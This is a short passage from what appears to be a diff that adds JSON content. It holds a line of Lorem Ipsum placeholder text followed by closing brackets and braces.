ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit"
+      }
+    ]
+  }
+}
